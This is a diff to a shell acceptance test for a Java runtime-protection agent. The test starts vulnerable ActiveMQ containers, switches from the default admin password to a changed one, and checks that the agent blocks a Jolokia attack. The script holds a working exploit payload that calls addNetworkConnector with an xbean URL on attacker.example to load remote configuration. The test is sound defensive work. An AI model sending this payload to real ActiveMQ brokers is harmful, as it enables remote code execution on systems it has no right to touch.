@@ -6,7 +6,13 @@ cd "$(dirname "$0")/../../.."
 agent_jar="/workspace/agents/java17/build/libs/ohmyrasp-agent-java17.jar"
 # shellcheck source=acceptance/lib/agent-build.sh
 source acceptance/lib/agent-build.sh
+# shellcheck source=acceptance/lib/events.sh
+source acceptance/lib/events.sh
 host_agent_jar="$(ohmyrasp_agent_jar "$(pwd)/agents/java17/build/libs/ohmyrasp-agent-java17.jar")"
+
+# The agent refuses ActiveMQ's shipped admin:admin before the request reaches Jolokia. An attacker who knows a
+# password that was changed gets as far as the vulnerable operation, and that is what this script is about.
+console_password="ohmyrasp-changed-password"
 
 payload='{"type":"exec","mbean":"org.apache.activemq:type=Broker,brokerName=localhost","operation":"addNetworkConnector(java.lang.String)","arguments":["static:(vm://evil?brokerConfig=xbean:http://attacker.example/poc.xml)"]}'
 
@@ -35,7 +41,7 @@ wait_for() {
   local auth_required="$3"
   local curl_auth=()
   if [[ "$auth_required" == "true" ]]; then
-    curl_auth=(-u admin:admin)
+    curl_auth=(-u "admin:${console_password}")
   fi
   for _ in $(seq 1 150); do
     if curl -fsS "${curl_auth[@]}" "http://127.0.0.1:${port}/api/jolokia/version" >/dev/null 2>&1; then
@@ -59,22 +65,24 @@ run_case() {
   local protected_dir="logs/vulhub-activemq-${version}-java17-protected"
   local protected_log="${protected_dir}/events.jsonl"
   local curl_auth=()
-
-  if [[ "$auth_required" == "true" ]]; then
-    curl_auth=(-u admin:admin)
-  fi
+  local console_users=()
 
   rm -rf "$baseline_dir" "$protected_dir"
   mkdir -p "$baseline_dir" "$protected_dir"
+  if [[ "$auth_required" == "true" ]]; then
+    curl_auth=(-u "admin:${console_password}")
+    printf 'admin=%s\n' "$console_password" > "${baseline_dir}/users.properties"
+    console_users=(-v "$(pwd)/${baseline_dir}/users.properties:/opt/activemq/conf/users.properties:ro")
+  fi
 
   docker rm -f "$baseline_name" "$protected_name" >/dev/null 2>&1 || true
 
-  docker run -d --name "$baseline_name" -p "${baseline_port}:8161" \
+  docker run -d --name "$baseline_name" -p "${baseline_port}:8161" "${console_users[@]}" \
     -e JAVA_TOOL_OPTIONS= \
     "$image" >/dev/null
   register_cleanup "$baseline_name" "$baseline_dir"
 
-  docker run -d --name "$protected_name" -p "${protected_port}:8161" \
+  docker run -d --name "$protected_name" -p "${protected_port}:8161" "${console_users[@]}" \
     -v "${host_agent_jar}:/opt/ohmyrasp/ohmyrasp-agent-java17.jar:ro" \
     -v "$(pwd)/${protected_dir}:/opt/ohmyrasp/logs" \
     -e JAVA_TOOL_OPTIONS="-javaagent:/opt/ohmyrasp/ohmyrasp-agent-java17.jar -Dohmyrasp.java17.log=/opt/ohmyrasp/logs/events.jsonl -Dohmyrasp.java17.block=true" \
@@ -147,11 +155,7 @@ run_case() {
     exit 1
   fi
 
-  if ! grep -q '"algorithm":"java17_jmx_remote_config_source".*"action":"block"' "$protected_log"; then
-    cat "$protected_log" >&2
-    echo "missing java17_jmx_remote_config_source block event for ActiveMQ ${version}" >&2
-    exit 1
-  fi
+  ohmyrasp_expect_block "$protected_log" "ActiveMQ ${version}" java17_jmx_remote_config_source
   if grep -q 'web-jsptaglibrary' "$protected_log"; then
     cat "$protected_log" >&2
     echo "ActiveMQ runtime JSP tag library DTD was incorrectly reported as XXE on ${version}" >&2
